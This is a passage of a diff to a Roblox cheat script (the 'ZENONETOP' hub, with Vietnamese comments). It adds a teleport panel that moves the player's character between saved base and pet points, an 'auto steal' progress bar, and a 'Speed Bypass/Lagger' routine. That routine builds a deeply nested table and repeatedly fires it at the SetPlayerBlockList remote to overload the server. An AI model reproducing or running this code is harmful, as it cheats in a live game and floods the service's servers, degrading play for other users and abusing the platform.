-            for _, setName in ipairs(_G._KawatanSkinSetOrder or {}) do
-                local entry = cards[setName]
-                if entry then loadCard(setName, entry) end
-                task.wait(0.12)
-            end
-        end)
-    end
-    _G._KawatanCloseSkinGallery = closeCatalog
-
-    closeBtn.Activated:Connect(closeCatalog)
-    backdrop.MouseButton1Click:Connect(function()
-        if panelDragging or (os.clock() - panelDragEndedAt) < 0.25 then return end
-        closeCatalog()
     end)
+    local landPos = Vector3.new(targetPos.X, landY, targetPos.Z)
 
-    do
-        local startInput, startPosition, dragInput
-        head.InputBegan:Connect(function(input)
-            if input.UserInputType ~= Enum.UserInputType.MouseButton1
-                and input.UserInputType ~= Enum.UserInputType.Touch then return end
-            panelDragging, startInput, startPosition, dragInput =
-                true, input.Position, panel.Position, input
+    -- Chỉ chờ 1–2 frame rơi rồi snap (nhanh như Ace drop)
+    local fallT = tick()
+    while tick() - fallT < 0.10 do
+        if not hrp or not hrp.Parent then break end
+        if hrp.Position.Y <= landY + 6 then break end
+        pcall(function()
+            hrp.AssemblyLinearVelocity = Vector3.new(0, -220, 0)
         end)
-        head.InputChanged:Connect(function(input)
-            if input.UserInputType == Enum.UserInputType.MouseMovement
-                or input.UserInputType == Enum.UserInputType.Touch then
-                dragInput = input
-            end
-        end)
-        hubConnect(UIS.InputChanged, function(input)
-            if not panelDragging then return end
-            if input ~= dragInput and input.UserInputType ~= Enum.UserInputType.MouseMovement then return end
-            local delta = input.Position - startInput
-            panel.Position = UDim2.new(startPosition.X.Scale, startPosition.X.Offset + delta.X,
-                startPosition.Y.Scale, startPosition.Y.Offset + delta.Y)
-        end)
-        hubConnect(UIS.InputEnded, function(input)
-            if not panelDragging then return end
-            if input == dragInput
-                or input.UserInputType == Enum.UserInputType.MouseButton1
-                or input.UserInputType == Enum.UserInputType.Touch then
-                panelDragging, dragInput = false, nil
-                panelDragEndedAt = os.clock()
-            end
-        end)
+        RS.Heartbeat:Wait()
     end
-end)()
 
-    _G._VexDuelsSkinGalleryRuntime = {
-        Destroy = function()
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsSkinGalleryRuntime = nil
-        end,
-    }
-end)()
+    pcall(function()
+        hrp.CFrame = CFrame.new(landPos)
+        hrp.AssemblyLinearVelocity = Vector3.zero
+        hrp.AssemblyAngularVelocity = Vector3.zero
+    end)
+    stopVel()
+
+    pcall(function()
+        hum.Sit = false
+        hum.PlatformStand = false
+        hum.AutoRotate = true
+        hum.Health = hum.MaxHealth
+        hum:ChangeState(Enum.HumanoidStateType.Running)
+    end)
+    pcall(function()
+        local cam = workspace.CurrentCamera
+        local h = LP.Character and LP.Character:FindFirstChildOfClass("Humanoid")
+        if cam and h then cam.CameraSubject = h end
+    end)
+	end
+	local function EquipFly(char)
+ char = char or LP.Character
+ local hum = char and char:FindFirstChildOfClass("Humanoid")
+ if not hum then return end
+ for _, n in ipairs({"Flying Carpet", "Carpet", "Witch's Broom", "Cloud"}) do
+ local t = char:FindFirstChild(n) or LP.Backpack:FindFirstChild(n)
+ if t and t:IsA("Tool") then pcall(function() hum:EquipTool(t) end) return end
+ end
+	end
+
+	-- restore markers
+	if SAVE_BASE then MARK_BASE = Marker(SAVE_BASE, Color3.fromRGB(255, 105, 180)) end
+	if SAVE_PET then MARK_PET = Marker(SAVE_PET, Color3.fromRGB(255, 140, 0)) end
+
+	pcall(function()
+ local old = PlayerGui:FindFirstChild("ZenonetopHubbTP")
+ if old then old:Destroy() end
+	end)
+	local gui = Instance.new("ScreenGui")
+	gui.Name = "ZenonetopHubbTP"
+	gui.ResetOnSpawn = false
+	gui.IgnoreGuiInset = true
+	gui.DisplayOrder = 80
+	gui.Enabled = (St.showTPPanel ~= false)
+	gui.Parent = PlayerGui
+
+	local Main = Instance.new("Frame")
+	Main.Name = "TPMain"
+	Main.Size = UDim2.new(0, 210, 0, 268)
+	Main.Position = UDim2.new(0.02, 0, 0.28, 0)
+	if type(St._tpMainPos) == "table" then
+ Main.Position = UDim2.new(St._tpMainPos[1], St._tpMainPos[2], St._tpMainPos[3], St._tpMainPos[4])
+	end
+	Main.BackgroundColor3 = Color3.fromRGB(14, 14, 20)
+	Main.BorderSizePixel = 0
+	Main.Active = true
+	Main.ClipsDescendants = true
+	Main.Parent = gui
+	Instance.new("UICorner", Main).CornerRadius = UDim.new(0, 12)
+
+	-- rainbow 7-color stroke
+	local stroke = Instance.new("UIStroke", Main)
+	stroke.Thickness = 2.2
+	stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	local rainbow = {
+ Color3.fromRGB(255, 0, 80),
+ Color3.fromRGB(255, 120, 0),
+ Color3.fromRGB(255, 220, 0),
+ Color3.fromRGB(40, 220, 80),
+ Color3.fromRGB(40, 180, 255),
+ Color3.fromRGB(120, 80, 255),
+ Color3.fromRGB(255, 60, 200),
+	}
+	task.spawn(function()
+ local i = 1
+ while Main and Main.Parent do
+ stroke.Color = rainbow[i]
+ i = i % #rainbow + 1
+ task.wait(0.12)
+ end
+	end)
+
+	-- header row
+	local ROW = 30
+	local PAD = 8
+	local function y(i) return 6 + (i - 1) * (ROW + 4) end
+
+	local LockBtn = Instance.new("TextButton", Main)
+	LockBtn.Size = UDim2.new(0, 54, 0, 24)
+	LockBtn.Position = UDim2.new(0, PAD, 0, y(1))
+	LockBtn.BackgroundColor3 = Color3.fromRGB(32, 32, 44)
+	LockBtn.Text = "UNLOCK"
+	LockBtn.TextColor3 = Color3.new(1,1,1)
+	LockBtn.Font = Enum.Font.GothamBold
+	LockBtn.TextSize = 10
+	Instance.new("UICorner", LockBtn).CornerRadius = UDim.new(0, 6)
+
+	local title = Instance.new("TextLabel", Main)
+	title.Size = UDim2.new(1, -100, 0, 24)
+	title.Position = UDim2.new(0, 64, 0, y(1))
+	title.BackgroundTransparency = 1
+	title.Text = "ZENONETOP TP"
+	title.TextColor3 = Color3.fromRGB(230, 210, 255)
+	title.Font = Enum.Font.GothamBold
+	title.TextSize = 13
+	title.TextXAlignment = Enum.TextXAlignment.Left
+
+	local CloseBtn = Instance.new("TextButton", Main)
+	CloseBtn.Size = UDim2.new(0, 26, 0, 24)
+	CloseBtn.Position = UDim2.new(1, -34, 0, y(1))
+	CloseBtn.BackgroundColor3 = Color3.fromRGB(32, 32, 44)
+	CloseBtn.Text = MINIMIZE and "+" or "−"
+	CloseBtn.TextColor3 = Color3.new(1,1,1)
+	CloseBtn.Font = Enum.Font.GothamBold
+	CloseBtn.TextSize = 16
+	Instance.new("UICorner", CloseBtn).CornerRadius = UDim.new(0, 6)
+
+	local body = Instance.new("Frame", Main)
+	body.Name = "Body"
+	body.Size = UDim2.new(1, -16, 0, 190)
+	body.Position = UDim2.new(0, PAD, 0, y(2))
+	body.BackgroundTransparency = 1
+	body.Visible = not MINIMIZE
+
+	local function mkBtn(text, row, col)
+ local b = Instance.new("TextButton", body)
+ b.Size = UDim2.new(1, 0, 0, ROW)
+ b.Position = UDim2.new(0, 0, 0, (row - 1) * (ROW + 4))
+ b.BackgroundColor3 = col
+ b.Text = text
+ b.TextColor3 = Color3.new(1,1,1)
+ b.Font = Enum.Font.GothamBold
+ b.TextSize = 12
+ Instance.new("UICorner", b).CornerRadius = UDim.new(0, 8)
+ return b
+	end
+	local function mkLabel(text, row)
+ local l = Instance.new("TextLabel", body)
+ l.Size = UDim2.new(1, -64, 0, ROW)
+ l.Position = UDim2.new(0, 0, 0, (row - 1) * (ROW + 4))
+ l.BackgroundTransparency = 1
+ l.Text = text
+ l.TextColor3 = Color3.fromRGB(180, 180, 200)
+ l.Font = Enum.Font.Gotham
+ l.TextSize = 11
+ l.TextXAlignment = Enum.TextXAlignment.Left
+ return l
+	end
+	local function mkAdj(row, onMinus, onPlus)
+ for i, s in ipairs({"-", "+"}) do
+ local b = Instance.new("TextButton", body)
+ b.Size = UDim2.new(0, 28, 0, 26)
+ b.Position = UDim2.new(1, -60 + (i - 1) * 30, 0, (row - 1) * (ROW + 4) + 2)
+ b.BackgroundColor3 = Color3.fromRGB(36, 36, 50)
+ b.Text = s
+ b.TextColor3 = Color3.new(1,1,1)
+ b.Font = Enum.Font.GothamBold
+ b.TextSize = 14
+ Instance.new("UICorner", b).CornerRadius = UDim.new(0, 6)
+ b.MouseButton1Click:Connect(s == "-" and onMinus or onPlus)
+ end
+	end
+
+	local BtnSaveBase = mkBtn("Luu Base", 1, Color3.fromRGB(110, 70, 190))
+	local BtnSavePet = mkBtn("Luu Pet", 2, Color3.fromRGB(210, 110, 40))
+	local LblBase = mkLabel("Base: " .. string.format("%.2f", DELAY_BASE) .. "s", 3)
+	local LblPet = mkLabel("Pet: " .. string.format("%.2f", DELAY_PET) .. "s", 4)
+	mkAdj(3, function()
+ DELAY_BASE = math.clamp(DELAY_BASE - 0.01, 0.01, 2)
+ St._delayBase = DELAY_BASE
+ LblBase.Text = "Base: " .. string.format("%.2f", DELAY_BASE) .. "s"
+ saveCfg()
+	end, function()
+ DELAY_BASE = math.clamp(DELAY_BASE + 0.01, 0.01, 2)
+ St._delayBase = DELAY_BASE
+ LblBase.Text = "Base: " .. string.format("%.2f", DELAY_BASE) .. "s"
+ saveCfg()
+	end)
+	mkAdj(4, function()
+ DELAY_PET = math.clamp(DELAY_PET - 0.01, 0.01, 2)
+ St._delayPet = DELAY_PET
+ LblPet.Text = "Pet: " .. string.format("%.2f", DELAY_PET) .. "s"
+ saveCfg()
+	end, function()
+ DELAY_PET = math.clamp(DELAY_PET + 0.01, 0.01, 2)
+ St._delayPet = DELAY_PET
+ LblPet.Text = "Pet: " .. string.format("%.2f", DELAY_PET) .. "s"
+ saveCfg()
+	end)
+
+	local BtnKey = mkBtn("PHIM: [X]", 5, Color3.fromRGB(45, 45, 60))
+	local settingKey = false
+	BtnKey.MouseButton1Click:Connect(function()
+ settingKey = true
+ BtnKey.Text = "Nhan phim..."
+	end)
+
+	local BtnTP = Instance.new("TextButton", Main)
+	BtnTP.Size = UDim2.new(1, -16, 0, 36)
+	BtnTP.Position = UDim2.new(0, PAD, 1, -44)
+	BtnTP.BackgroundColor3 = Color3.fromRGB(140, 90, 255)
+	BtnTP.Text = "TP [X]"
+	BtnTP.TextColor3 = Color3.new(1,1,1)
+	BtnTP.Font = Enum.Font.GothamBlack
+	BtnTP.TextSize = 14
+	Instance.new("UICorner", BtnTP).CornerRadius = UDim.new(0, 10)
+
+	if MINIMIZE then
+ Main.Size = UDim2.new(0, 180, 0, 82)
+ BtnTP.Position = UDim2.new(0, PAD, 0, 38)
+ body.Visible = false
+	end
+
+	BtnSaveBase.MouseButton1Click:Connect(function()
+ local h = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
+ if not h then return end
+ SAVE_BASE = h.Position
+ St._saveBase = {SAVE_BASE.X, SAVE_BASE.Y, SAVE_BASE.Z}
+ clearMark(MARK_BASE)
+ MARK_BASE = Marker(SAVE_BASE, Color3.fromRGB(255, 105, 180))
+ saveCfg()
+ BtnSaveBase.Text = "Da luu Base"
+ task.delay(0.7, function() BtnSaveBase.Text = "Luu Base" end)
+	end)
+	BtnSavePet.MouseButton1Click:Connect(function()
+ local h = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
+ if not h then return end
+ SAVE_PET = h.Position
+ St._savePet = {SAVE_PET.X, SAVE_PET.Y, SAVE_PET.Z}
+ clearMark(MARK_PET)
+ MARK_PET = Marker(SAVE_PET, Color3.fromRGB(255, 140, 0))
+ saveCfg()
+ BtnSavePet.Text = "Da luu Pet"
+ task.delay(0.7, function() BtnSavePet.Text = "Luu Pet" end)
+	end)
+
+	local function StartTP()
+ if IS_TPING or settingKey then return end
+ -- re-read from St in case table updated
+ SAVE_BASE = toVec(St._saveBase) or SAVE_BASE
+ SAVE_PET = toVec(St._savePet) or SAVE_PET
+ task.spawn(function()
+ local C0 = LP.Character
+ local HRP = C0 and C0:FindFirstChild("HumanoidRootPart")
+ if not HRP then
+ BtnTP.Text = "No character"
+ task.wait(0.8)
+ BtnTP.Text = "TP [" .. KEYBIND_TP.Name .. "]"
+ return
+ end
+ if not SAVE_BASE and not SAVE_PET then
+ BtnTP.Text = "Chua luu diem"
+ task.wait(0.9)
+ BtnTP.Text = "TP [" .. KEYBIND_TP.Name .. "]"
+ return
+ end
+ IS_TPING = true
+ BtnTP.Text = "Dang TP..."
+ local ok, err = pcall(function()
+ if (SAVE_BASE and not SAVE_PET) or (SAVE_PET and not SAVE_BASE) then
+ ChilliDrop(HRP, SAVE_BASE or SAVE_PET, C0)
+ else
+ EquipFly(C0)
+ SmoothTP(HRP, SAVE_BASE)
+ task.wait(tonumber(DELAY_BASE) or 0.15)
+ C0 = LP.Character or C0
+ HRP = C0 and C0:FindFirstChild("HumanoidRootPart") or HRP
+ if HRP and SAVE_PET then SmoothTP(HRP, SAVE_PET) end
+ end
+ end)
+ if not ok then
+ warn("[TP] error:", err)
+ BtnTP.Text = "Loi TP"
+ task.wait(0.8)
+ end
+ IS_TPING = false
+ BtnTP.Text = "TP [" .. KEYBIND_TP.Name .. "]"
+ end)
+	end
+	BtnTP.MouseButton1Click:Connect(StartTP)
+
+	LockBtn.MouseButton1Click:Connect(function()
+ panelLocked = not panelLocked
+ LockBtn.Text = panelLocked and "LOCK" or "UNLOCK"
+ LockBtn.BackgroundColor3 = panelLocked and Color3.fromRGB(160, 50, 70) or Color3.fromRGB(32, 32, 44)
+ saveCfg()
+	end)
+	CloseBtn.MouseButton1Click:Connect(function()
+ MINIMIZE = not MINIMIZE
+ St._tpMinimized = MINIMIZE
+ body.Visible = not MINIMIZE
+ if MINIMIZE then
+ Main.Size = UDim2.new(0, 180, 0, 82)
+ BtnTP.Position = UDim2.new(0, PAD, 0, 38)
+ CloseBtn.Text = "+"
+ else
+ Main.Size = UDim2.new(0, 210, 0, 268)
+ BtnTP.Position = UDim2.new(0, PAD, 1, -44)
+ CloseBtn.Text = "−"
+ end
+ saveCfg()
+	end)
+
+	do
+ local dragging, dragStart, startPos
+ Main.InputBegan:Connect(function(input)
+ if panelLocked then return end
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true
+ dragStart = input.Position
+ startPos = Main.Position
+ input.Changed:Connect(function()
+ if input.UserInputState == Enum.UserInputState.End then
+ dragging = false
+ St._tpMainPos = {Main.Position.X.Scale, Main.Position.X.Offset, Main.Position.Y.Scale, Main.Position.Y.Offset}
+ saveCfg()
+ end
+ end)
+ end
+ end)
+ UIS.InputChanged:Connect(function(input)
+ if not dragging or panelLocked then return end
+ if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+ local d = input.Position - dragStart
+ Main.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+ end)
+	end
+
+	UIS.InputBegan:Connect(function(input, gp)
+ if gp then return end
+ if settingKey and input.UserInputType == Enum.UserInputType.Keyboard then
+ KEYBIND_TP = input.KeyCode
+ St._keyTP = KEYBIND_TP.Name
+ settingKey = false
+ BtnKey.Text = "PHIM: [" .. KEYBIND_TP.Name .. "]"
+ BtnTP.Text = "TP [" .. KEYBIND_TP.Name .. "]"
+ saveCfg()
+ return
+ end
+ if input.KeyCode == KEYBIND_TP then StartTP() end
+	end)
+
+	print("[ZENONETOP] Compact TP panel ready | rainbow | markers | key X")
+end)
+
+
+
+
+-- ============================================================
+-- STEAL BAR only (RARA style) — NO external Auto Steal GUI
+-- Hiện khi Auto Steal ON | kéo được | chỉnh size
+-- ============================================================
+task.spawn(function()
+	-- kill external auto-steal panels from embedded script
+	-- Chỉ xoá panel auto-steal CỦA VIS (trùng), KHÔNG huỷ steal bar script khác (lkz…)
+	local function killStealGuis()
+ pcall(function()
+ local parents = {PlayerGui}
+ pcall(function() table.insert(parents, game:GetService("CoreGui")) end)
+ pcall(function() if gethui then table.insert(parents, gethui()) end end)
+ local own = {
+ visautostealgui = true,
+ visautosteal = true,
+ aceautosteal = true,
+ vis_auto_steal = true,
+ }
+ for _, parent in ipairs(parents) do
+ for _, g in ipairs(parent:GetChildren()) do
+ local n = (g.Name or ""):lower():gsub("%s+", "")
+ -- giữ ZenonetopStealBarOnly + bar script khác
+ if n == "visstealbaronly" then
+ -- keep
+ elseif own[n] or n:find("visautosteal", 1, true) then
+ pcall(function() g:Destroy() end)
+ end
+ end
+ end
+ end)
+	end
+	killStealGuis()
+	-- không loop destroy 0.5s (tránh đụng bar lkz) — chỉ clean 1 lần lúc load
+
+
+	pcall(function()
+ local o = PlayerGui:FindFirstChild("ZenonetopStealBarOnly")
+ if o then o:Destroy() end
+	end)
+
+	local gui = Instance.new("ScreenGui")
+	gui.Name = "ZenonetopStealBarOnly"
+	gui.ResetOnSpawn = false
+	gui.IgnoreGuiInset = true
+	gui.DisplayOrder = 200000 -- đè lên bar script khác, không xoá chúng
+	gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	gui.Parent = PlayerGui
+
+	local scale = tonumber(St.stealBarScale) or 1
+	local barW, barH = math.floor(280 * scale), math.floor(36 * scale)
+
+	local frame = Instance.new("Frame")
+	frame.Name = "StealBar"
+	frame.Size = UDim2.new(0, barW, 0, barH)
+	if type(St._stealBarPos) == "table" then
+ frame.Position = UDim2.new(St._stealBarPos[1], St._stealBarPos[2], St._stealBarPos[3], St._stealBarPos[4])
+	else
+ frame.Position = UDim2.new(0.5, -barW/2, 0.12, 0)
+	end
+	frame.BackgroundColor3 = Color3.fromRGB(18, 20, 28)
+	frame.BackgroundTransparency = 0.15
+	frame.BorderSizePixel = 0
+	frame.Visible = true
+	frame.Active = true
+	frame.Parent = gui
+	Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 10)
+	local stroke = Instance.new("UIStroke", frame)
+	stroke.Color = Color3.fromRGB(70, 90, 140)
+	stroke.Thickness = 1.2
+
+	local title = Instance.new("TextLabel", frame)
+	title.Name = "Title"
+	title.Size = UDim2.new(0.42, 0, 1, 0)
+	title.Position = UDim2.new(0, 10, 0, 0)
+	title.BackgroundTransparency = 1
+	title.Text = "STEALING..."
+	title.TextColor3 = Color3.fromRGB(200, 220, 255)
+	title.Font = Enum.Font.GothamBold
+	title.TextSize = 11
+	title.TextXAlignment = Enum.TextXAlignment.Left
+
+	local track = Instance.new("Frame", frame)
+	track.Name = "Track"
+	track.Size = UDim2.new(0.38, 0, 0, 8)
+	track.Position = UDim2.new(0.40, 0, 0.5, -4)
+	track.BackgroundColor3 = Color3.fromRGB(30, 35, 50)
+	track.BorderSizePixel = 0
+	Instance.new("UICorner", track).CornerRadius = UDim.new(1, 0)
+
+	local fill = Instance.new("Frame", track)
+	fill.Name = "Fill"
+	fill.Size = UDim2.new(0, 0, 1, 0)
+	fill.BackgroundColor3 = Color3.fromRGB(100, 255, 160)
+	fill.BorderSizePixel = 0
+	Instance.new("UICorner", fill).CornerRadius = UDim.new(1, 0)
+	local grad = Instance.new("UIGradient", fill)
+	grad.Color = ColorSequence.new({
+ ColorSequenceKeypoint.new(0, Color3.fromRGB(80, 220, 140)),
+ ColorSequenceKeypoint.new(1, Color3.fromRGB(180, 255, 210)),
+	})
+
+	local pctLbl = Instance.new("TextLabel", frame)
+	pctLbl.Name = "Pct"
+	pctLbl.Size = UDim2.new(0.18, -8, 1, 0)
+	pctLbl.Position = UDim2.new(0.80, 0, 0, 0)
+	pctLbl.BackgroundTransparency = 1
+	pctLbl.Text = "0%"
+	pctLbl.TextColor3 = Color3.fromRGB(180, 200, 230)
+	pctLbl.Font = Enum.Font.GothamBold
+	pctLbl.TextSize = 11
+	pctLbl.TextXAlignment = Enum.TextXAlignment.Right
+
+	-- FPS + Ping (Empire style)
+	local metaLbl = Instance.new("TextLabel", frame)
+	metaLbl.Name = "MetaFpsPing"
+	metaLbl.Size = UDim2.new(0.55, 0, 0, 14)
+	metaLbl.Position = UDim2.new(0, 10, 1, -16)
+	metaLbl.BackgroundTransparency = 1
+	metaLbl.Text = "FPS // -- PING // -- ms"
+	metaLbl.TextColor3 = Color3.fromRGB(140, 145, 165)
+	metaLbl.Font = Enum.Font.GothamBold
+	metaLbl.TextSize = 10
+	metaLbl.TextXAlignment = Enum.TextXAlignment.Left
+	metaLbl.ZIndex = 5
+	-- enlarge bar a bit for meta
+	frame.Size = UDim2.new(0, barW, 0, math.max(barH, 48))
+	task.spawn(function()
+ local fps, frames, t0 = 60, 0, tick()
+ local pingMs = "--"
+ while gui and gui.Parent do
+ frames = frames + 1
+ if tick() - t0 >= 0.5 then
+ fps = math.floor(frames / (tick() - t0) + 0.5)
+ frames = 0
+ t0 = tick()
+ pcall(function()
+ local p = LP:GetNetworkPing()
+ if typeof(p) == "number" then
+ pingMs = tostring(math.floor(p * 1000 + 0.5))
+ end
+ end)
+ metaLbl.Text = string.format("FPS // %s PING // %s ms", tostring(fps), tostring(pingMs))
+ end
+ task.wait()
+ end
+	end)
+
+	-- size +/- corner
+	local szMinus = Instance.new("TextButton", frame)
+	szMinus.Size = UDim2.new(0, 16, 0, 16)
+	szMinus.Position = UDim2.new(1, -34, 0, 2)
+	szMinus.BackgroundColor3 = Color3.fromRGB(40, 40, 55)
+	szMinus.Text = "−"
+	szMinus.TextColor3 = Color3.new(1,1,1)
+	szMinus.TextSize = 12
+	szMinus.Font = Enum.Font.GothamBold
+	szMinus.ZIndex = 3
+	Instance.new("UICorner", szMinus).CornerRadius = UDim.new(1, 0)
+	local szPlus = Instance.new("TextButton", frame)
+	szPlus.Size = UDim2.new(0, 16, 0, 16)
+	szPlus.Position = UDim2.new(1, -16, 0, 2)
+	szPlus.BackgroundColor3 = Color3.fromRGB(40, 40, 55)
+	szPlus.Text = "+"
+	szPlus.TextColor3 = Color3.new(1,1,1)
+	szPlus.TextSize = 12
+	szPlus.Font = Enum.Font.GothamBold
+	szPlus.ZIndex = 3
+	Instance.new("UICorner", szPlus).CornerRadius = UDim.new(1, 0)
+
+	local function applyScale()
+ scale = math.clamp(tonumber(St.stealBarScale) or 1, 0.5, 2.5)
+ St.stealBarScale = scale
+ barW = math.floor(280 * scale)
+ barH = math.max(28, math.floor(42 * scale)) -- cao hơn một chút cho FPS line
+ frame.Size = UDim2.new(0, barW, 0, barH)
+ if title then title.TextSize = math.max(9, math.floor(11 * scale)) end
+ if pctLbl then pctLbl.TextSize = math.max(9, math.floor(11 * scale)) end
+ local meta = frame:FindFirstChild("MetaFpsPing")
+ if meta then
+ meta.TextSize = math.max(8, math.floor(10 * scale))
+ meta.Size = UDim2.new(0.55, 0, 0, math.max(12, math.floor(14 * scale)))
+ meta.Position = UDim2.new(0, 10, 1, -math.max(14, math.floor(16 * scale)))
+ end
+ local fill = frame:FindFirstChild("Fill") or frame:FindFirstChild("BarFill")
+ -- progress row height scale if exists
+ for _, ch in ipairs(frame:GetChildren()) do
+ if ch:IsA("Frame") and (ch.Name == "BarBg" or ch.Name == "Progress" or ch.Name == "FillBg") then
+ pcall(function()
+ ch.Size = UDim2.new(ch.Size.X.Scale, ch.Size.X.Offset, 0, math.max(6, math.floor(10 * scale)))
+ end)
+ end
+ end
+ pcall(saveCfg)
+	end
+	szMinus.Active = true
+	szPlus.Active = true
+	szMinus.ZIndex = 20
+	szPlus.ZIndex = 20
+	local function onMinus()
+ St.stealBarScale = math.clamp((tonumber(St.stealBarScale) or 1) - 0.1, 0.5, 2.5)
+ applyScale()
+	end
+	local function onPlus()
+ St.stealBarScale = math.clamp((tonumber(St.stealBarScale) or 1) + 0.1, 0.5, 2.5)
+ applyScale()
+	end
+	szMinus.MouseButton1Click:Connect(onMinus)
+	szMinus.MouseButton1Down:Connect(onMinus)
+	szMinus.Activated:Connect(onMinus)
+	szPlus.MouseButton1Click:Connect(onPlus)
+	szPlus.MouseButton1Down:Connect(onPlus)
+	szPlus.Activated:Connect(onPlus)
+	-- apply saved scale on build
+	pcall(applyScale)
+
+	-- drag
+	do
+ local dragging, dragStart, startPos
+ frame.InputBegan:Connect(function(input)
+ if St.guiLock then return end
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true
+ dragStart = input.Position
+ startPos = frame.Position
+ input.Changed:Connect(function()
+ if input.UserInputState == Enum.UserInputState.End then
+ dragging = false
+ St._stealBarPos = {frame.Position.X.Scale, frame.Position.X.Offset, frame.Position.Y.Scale, frame.Position.Y.Offset}
+ saveCfg()
+ end
+ end)
+ end
+ end)
+ UIS.InputChanged:Connect(function(input)
+ if not dragging or St.guiLock then return end
+ if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+ local d = input.Position - dragStart
+ frame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+ end)
+	end
+
+	-- progress loop — TẮT auto steal: giữ bar, chỉ về 0% (không ẩn bar)
+	frame.Visible = true
+	RS.RenderStepped:Connect(function()
+ local on = St.autoSteal == true
+ -- luôn hiện bar; OFF chỉ dừng logic + 0%
+ frame.Visible = true
+ local p = 0
+ if on then
+ p = math.clamp(tonumber(_G.AceStealBarProgress) or 0, 0, 1)
+ else
+ -- OFF: force 0
+ _G.AceStealBarProgress = 0
+ p = 0
+ end
+ fill.Size = UDim2.new(p, 0, 1, 0)
+ local pct = math.floor(p * 100 + 0.5)
+ pctLbl.Text = tostring(pct) .. "%"
+ if not on then
+ title.Text = "OFF"
+ title.TextColor3 = Color3.fromRGB(160, 160, 170)
+ pctLbl.TextColor3 = Color3.fromRGB(150, 150, 160)
+ elseif p > 0.01 then
+ title.Text = "STEALING..."
+ title.TextColor3 = Color3.fromRGB(180, 220, 255)
+ if pct >= 100 then
+ pctLbl.TextColor3 = Color3.fromRGB(120, 255, 160)
+ elseif pct >= 75 then
+ pctLbl.TextColor3 = Color3.fromRGB(255, 230, 100)
+ else
+ pctLbl.TextColor3 = Color3.fromRGB(200, 210, 230)
+ end
+ else
+ title.Text = "READY"
+ title.TextColor3 = Color3.fromRGB(140, 255, 180)
+ pctLbl.Text = "0%"
+ pctLbl.TextColor3 = Color3.fromRGB(180, 200, 230)
+ end
+	end)
+
+	-- override StealBar API to drive this bar
+	_G.StealBar = {
+ SetProgress = function(p)
+ _G.AceStealBarProgress = math.clamp(tonumber(p) or 0, 0, 1)
+ end,
+ Reset = function()
+ _G.AceStealBarProgress = 0
+ end,
+ SetState = function(state)
+ if tostring(state) == "SUCCESS" then
+ _G.AceStealBarProgress = 1
+ end
+ end,
+	}
+
+	
+----------------------------------------------------------------
+-- 
+----------------------------------------------------------------
+-- ACE SPEED BYPASS (full) — mini = ON/OFF EN + Lock | scale panels
+----------------------------------------------------------------
+-- ===== ZENONETOP FULL: Speed Bypass + Lagger V2 (replace All Gear old panels) =====
+-- ZenonetopBypass — Speed Bypass (Noxa-style UI + keybind PC + minimize + bg)
+-- ============================================================
+task.spawn(function()
+	local Players = game:GetService("Players")
+	local LP = Players.LocalPlayer
+	local UserInputService = game:GetService("UserInputService")
+	local UIS = UserInputService
+	local DEPTH = 296
+	local SPAM_DELAY = 0.12
+	local running = false
+	local bomb = nil
+	local spamThread = nil
+	local ConfigFile = "ZenonetopBypass.json"
+	-- Dùng full list BackgroundIDs của (1–50+)
+	local BG_IDS = (BackgroundIDs and #BackgroundIDs > 0) and BackgroundIDs or {
+ "89504528485163", "108697485255882", "71211662493854", "118953269416540", "106345334781345",
+	}
+
+	local function buildBomb(power)
+ local maintable = {}
+ local spammedtable = {{}}
+ local z = spammedtable[1]
+ for i = 1, DEPTH do
+ local tableins = {}
+ table.insert(z, tableins)
+ z = tableins
+ end
+ local maxRep = math.floor((tonumber(power) or 97000) / (DEPTH + 2))
+ maxRep = math.clamp(maxRep, 1, 50000)
+ for i = 1, maxRep do
+ table.insert(maintable, spammedtable)
+ end
+ return maintable
+	end
+
+	local function stopBypass()
+ running = false
+ if spamThread then pcall(function() task.cancel(spamThread) end) end
+ bomb = nil
+ spamThread = nil
+	end
+
+	local function startBypass(power)
+ stopBypass()
+ running = true
+ bomb = buildBomb(power)
+ spamThread = task.spawn(function()
+ while running do
+ if bomb then
+ pcall(function()
+ game:GetService("RobloxReplicatedStorage").SetPlayerBlockList:FireServer(bomb)
+ end)
+ end
+ task.wait(SPAM_DELAY)
+ end
+ end)
+	end
+
+	_G.AceSetVisBypassEnabled = function(on, power)
+ if on then startBypass(power or 97000) else stopBypass() end
+	end
+	_G.AceToggleVisBypass = function(power)
+ if running then stopBypass() else startBypass(power or 97000) end
+ return running
+	end
+	_G.AceVisBypassActive = function() return running end
+
+	local savedPos = nil
+	local savedBgIndex = 1
+	local boundKey = Enum.KeyCode.V
+	local waitingForKey = false
+	local savedPanelOpen = false
+	local savedMinimized = false
+	local savedWantedActive = false
+	pcall(function()
+ if isfile and isfile(ConfigFile) then
+ local data = game:GetService("HttpService"):JSONDecode(readfile(ConfigFile))
+ if type(data.Pos) == "table" then savedPos = data.Pos end
+ if data.Power then _G.AceVisBypassPower = tonumber(data.Power) or 97000 end
+ if data.BgIndex then savedBgIndex = math.clamp(tonumber(data.BgIndex) or 1, 1, #BG_IDS) end
+ if type(data.Keybind) == "string" and Enum.KeyCode[data.Keybind] then
+ boundKey = Enum.KeyCode[data.Keybind]
+ end
+ -- Nhớ panel mở / minimize / bypass đang ON trước khi out
+ savedPanelOpen = data.PanelOpen == true
+ savedMinimized = data.Minimized == true
+ savedWantedActive = data.WantedActive == true
+ _G.AceVisBypassPanelOpen = savedPanelOpen
+ end
+	end)
+
+	-- State snapshot (khai báo sớm để saveCfg luôn đọc được)
+	local uiMinimized = false
+	local uiWantedActive = false
+	local uiActive = false
+
